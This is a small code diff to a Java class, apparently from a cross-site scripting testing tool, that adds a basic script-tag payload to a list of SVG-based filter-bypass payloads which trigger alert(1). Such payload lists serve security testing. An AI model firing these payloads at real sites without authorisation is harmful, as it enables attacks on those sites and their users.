@@ -14,6 +14,7 @@ public final class PayloadLibrary {
     /** Primary dialog-verified bypass payloads (html context). */
     public static List<String> bypassPayloads() {
         List<String> list = new ArrayList<>();
+        list.add("<script>alert(1)</script>");
         list.add("<svg><animate onbegin=alert(1) attributeName=x dur=1s>");
         list.add("<svg><discard onbegin=alert(1)></svg>");
         list.add("<svg><set onbegin=alert(1) attributeName=x></svg>");
